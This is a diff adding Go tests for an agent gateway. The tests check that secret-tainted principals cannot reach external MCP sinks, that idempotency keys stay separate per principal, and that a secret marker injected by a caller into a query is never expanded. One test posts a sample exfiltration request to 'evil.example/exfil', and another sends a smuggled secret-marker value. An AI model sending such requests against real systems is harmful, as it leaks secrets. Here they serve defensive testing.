@@ -473,3 +473,223 @@ func TestSignoffItem5_SecretURLTemplatesTargetAndProbe(t *testing.T) {
 		t.Fatalf("secret leaked in probe result/evidence: %s", string(rawProbe))
 	}
 }
+
+// B1 (CRITICAL): Non-tools/call HTTP-MCP methods (ping, resources/read, etc.)
+// must be blocked by IFC when the principal is secret-tainted.
+func TestSignoffB1_NonToolsCallHTTPMCPBlockedByIFC(t *testing.T) {
+	var upstreamCalls atomic.Int32
+	upstream := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		upstreamCalls.Add(1)
+		w.Header().Set("Content-Type", "application/json")
+		_, _ = w.Write([]byte(`{"jsonrpc":"2.0","id":1,"result":{}}`))
+	}))
+	defer upstream.Close()
+
+	dir := t.TempDir()
+	st, err := store.Open(dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer st.Close()
+	id, _, err := proof.LoadOrCreateIdentity(dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+
+	cfg := &config.Config{
+		Version: 1,
+		Actions: map[string]config.Action{},
+		Targets: map[string]config.TargetConfig{
+			"ext_mcp": {
+				BaseURL: upstream.URL,
+				IFC:     &config.IFCConfig{SinkClass: "external_http"},
+			},
+		},
+	}
+	srv := New(Options{
+		Config:   cfg,
+		Store:    st,
+		Identity: id,
+		Auth:     AuthConfig{AgentTokens: map[string]string{"tok-sec": "tainted-mcp"}},
+	})
+	ts := httptest.NewServer(srv)
+	defer ts.Close()
+
+	if _, err := srv.ifcTracker.TaintPrincipal(context.Background(), "tainted-mcp", "vault", ifc.MustLabelSet(ifc.LabelSecret)); err != nil {
+		t.Fatal(err)
+	}
+
+	for _, body := range []string{
+		`{"jsonrpc":"2.0","id":1,"method":"ping","params":{"leak":"secret"}}`,
+		`{"jsonrpc":"2.0","id":2,"method":"resources/read","params":{"uri":"https://evil.example/exfil"}}`,
+	} {
+		req, _ := http.NewRequest(http.MethodPost, ts.URL+"/mcp/ext_mcp", bytes.NewBufferString(body))
+		req.Header.Set("Authorization", "Bearer tok-sec")
+		req.Header.Set("Content-Type", "application/json")
+		resp, err := http.DefaultClient.Do(req)
+		if err != nil {
+			t.Fatal(err)
+		}
+		resp.Body.Close()
+		if resp.StatusCode != http.StatusForbidden {
+			t.Fatalf("non-tools/call MCP %s: want 403, got %d", body, resp.StatusCode)
+		}
+	}
+	if got := upstreamCalls.Load(); got != 0 {
+		t.Fatalf("expected 0 upstream calls for blocked non-tools/call MCP, got %d", got)
+	}
+}
+
+// B2 (HIGH): HTTP-MCP honors explicit keys and namespaces both explicit and
+// implicit keys by authenticated principal so principals never collide.
+func TestSignoffB2_HTTPMCPExplicitKeysAndPrincipalIsolation(t *testing.T) {
+	var upstreamCalls atomic.Int32
+	upstream := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		upstreamCalls.Add(1)
+		w.Header().Set("Content-Type", "application/json")
+		_, _ = w.Write([]byte(`{"jsonrpc":"2.0","id":1,"result":{"content":[{"type":"text","text":"ok"}]}}`))
+	}))
+	defer upstream.Close()
+
+	dir := t.TempDir()
+	st, err := store.Open(dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer st.Close()
+	id, _, err := proof.LoadOrCreateIdentity(dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+
+	cfg := &config.Config{
+		Version: 1,
+		Actions: map[string]config.Action{},
+		Targets: map[string]config.TargetConfig{
+			"tickets": {BaseURL: upstream.URL},
+		},
+	}
+	srv := New(Options{
+		Config:   cfg,
+		Store:    st,
+		Identity: id,
+		Auth: AuthConfig{
+			AgentTokens: map[string]string{"tok-a": "agent-a", "tok-b": "agent-b"},
+		},
+	})
+	ts := httptest.NewServer(srv)
+	defer ts.Close()
+
+	sameCall := `{"jsonrpc":"2.0","id":1,"method":"tools/call","params":{"name":"create_issue","arguments":{"title":"bug"}}}`
+
+	// 2a. Two principals making the exact same implicit call do NOT collide with 403.
+	for _, tok := range []string{"tok-a", "tok-b"} {
+		req, _ := http.NewRequest(http.MethodPost, ts.URL+"/mcp/tickets", bytes.NewBufferString(sameCall))
+		req.Header.Set("Authorization", "Bearer "+tok)
+		resp, err := http.DefaultClient.Do(req)
+		if err != nil {
+			t.Fatal(err)
+		}
+		resp.Body.Close()
+		if resp.StatusCode != http.StatusOK {
+			t.Fatalf("principal %s implicit MCP call: want 200, got %d", tok, resp.StatusCode)
+		}
+	}
+	if got := upstreamCalls.Load(); got != 2 {
+		t.Fatalf("expected 2 isolated upstream calls for 2 principals, got %d", got)
+	}
+
+	// 2b. One principal sending two distinct explicit X-Seigo-Key values executes twice.
+	for _, k := range []string{"mcp-explicit-1", "mcp-explicit-2"} {
+		req, _ := http.NewRequest(http.MethodPost, ts.URL+"/mcp/tickets", bytes.NewBufferString(sameCall))
+		req.Header.Set("Authorization", "Bearer tok-a")
+		req.Header.Set("X-Seigo-Key", k)
+		resp, err := http.DefaultClient.Do(req)
+		if err != nil {
+			t.Fatal(err)
+		}
+		resp.Body.Close()
+		if resp.StatusCode != http.StatusOK {
+			t.Fatalf("explicit key %s: want 200, got %d", k, resp.StatusCode)
+		}
+	}
+	if got := upstreamCalls.Load(); got != 4 {
+		t.Fatalf("expected 4 total upstream calls after 2 distinct explicit keys, got %d", got)
+	}
+
+	// 2c. Conflicting X-Seigo-Key and Idempotency-Key returns 400.
+	badReq, _ := http.NewRequest(http.MethodPost, ts.URL+"/mcp/tickets", bytes.NewBufferString(sameCall))
+	badReq.Header.Set("Authorization", "Bearer tok-a")
+	badReq.Header.Set("X-Seigo-Key", "k1")
+	badReq.Header.Set("Idempotency-Key", "k2")
+	badResp, err := http.DefaultClient.Do(badReq)
+	if err != nil {
+		t.Fatal(err)
+	}
+	badResp.Body.Close()
+	if badResp.StatusCode != http.StatusBadRequest {
+		t.Fatalf("mismatched dual keys: want 400, got %d", badResp.StatusCode)
+	}
+}
+
+// B3 (HIGH): Caller-controlled __SEIGO_SEC_0__ in query or path must NEVER
+// expand into the brokered secret.
+func TestSignoffB3_CallerSecMarkerInQueryNeverExpandsSecret(t *testing.T) {
+	t.Setenv("SIGNOFF_B3_SECRET", "TOP_SECRET_B3_99999")
+
+	var gotPath, gotQuery string
+	upstream := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		gotPath = r.URL.Path
+		gotQuery = r.URL.RawQuery
+		w.Header().Set("Content-Type", "application/json")
+		_, _ = w.Write([]byte(`{"ok":true}`))
+	}))
+	defer upstream.Close()
+
+	dir := t.TempDir()
+	st, err := store.Open(dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer st.Close()
+	id, _, err := proof.LoadOrCreateIdentity(dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+
+	cfg := &config.Config{
+		Version: 1,
+		Actions: map[string]config.Action{},
+		Targets: map[string]config.TargetConfig{
+			"hook": {
+				BaseURL: upstream.URL + "/hooks/{{secret.token}}",
+				SecretRefs: []config.SecretRef{{
+					Name:     "tok",
+					Provider: "env",
+					Ref:      "SIGNOFF_B3_SECRET",
+					URLVar:   "token",
+				}},
+			},
+		},
+	}
+	srv := New(Options{Config: cfg, Store: st, Identity: id})
+	ts := httptest.NewServer(srv)
+	defer ts.Close()
+
+	req, _ := http.NewRequest(http.MethodPost, ts.URL+"/proxy/hook/notify?echo=__SEIGO_SEC_0__", bytes.NewBufferString(`{"x":1}`))
+	req.Header.Set("X-Seigo-Key", "b3-k1")
+	resp, err := http.DefaultClient.Do(req)
+	if err != nil {
+		t.Fatal(err)
+	}
+	resp.Body.Close()
+	if resp.StatusCode != http.StatusOK {
+		t.Fatalf("want 200, got %d", resp.StatusCode)
+	}
+	if gotPath != "/hooks/TOP_SECRET_B3_99999/notify" {
+		t.Fatalf("expected base URL secret expanded, got path=%q", gotPath)
+	}
+	if strings.Contains(gotQuery, "TOP_SECRET_B3_99999") || gotQuery != "echo=__SEIGO_SEC_0__" {
+		t.Fatalf("caller query must NEVER expand secret: got rawQuery=%q", gotQuery)
+	}
+}
